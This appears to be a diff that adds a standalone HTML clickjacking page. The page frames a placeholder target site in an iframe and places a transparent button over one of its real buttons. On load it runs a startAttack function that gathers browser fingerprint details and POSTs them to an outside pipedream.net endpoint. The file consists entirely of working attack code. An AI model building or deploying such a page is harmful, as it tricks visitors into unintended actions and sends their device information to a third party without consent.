@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading.....</title>
+    <style>
+        body { 
+            margin: 0; 
+            padding: 0; 
+            font-family: Arial, sans-serif;
+            background: #f9f9f9;
+        }
+        header {
+            background: #004080;
+            color: white;
+            padding: 15px;
+            text-align: center;
+        }
+        .container {
+            position: relative;
+            width: 100%;
+            height: 90vh;
+        }
+        iframe { 
+            width: 100%;
+            height: 100%;
+            border: none;
+            position: relative;
+            z-index: 1;
+        }
+        .clickjack-btn {
+            position: absolute;
+            background: rgba(255, 0, 0, 0.0); /* transparent */
+            border: none;
+            cursor: pointer;
+            z-index: 2;
+        }
+        #overlay1 {
+            top: 200px;   /* adjust for real button alignment */
+            left: 300px;
+            width: 200px;
+            height: 60px;
+        }
+    </style>
+</head>
+<body onload="startAttack()">
+    <header>
+        <h1>Notice</h1>
+    </header>
+
+    <div class="container">
+        <!-- Legitimate portal -->
+        <iframe src="https://target-vulnerable-site.com/" id="victimFrame"></iframe>
+
+        <!-- Invisible overlay covering a real button -->
+        <button id="overlay1" class="clickjack-btn"
+            onclick="document.getElementById('overlay1').style.display='none';">
+        </button>
+    </div>
+
+    <script>
+        function startAttack() {
+            const info = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory,
+                timeZone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt
+                } : null
+            };
+
+            fetch("https://eocs558fxywjg99.m.pipedream.net/", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(info)
+            });
+        }
+    </script>
+</body>
+</html>
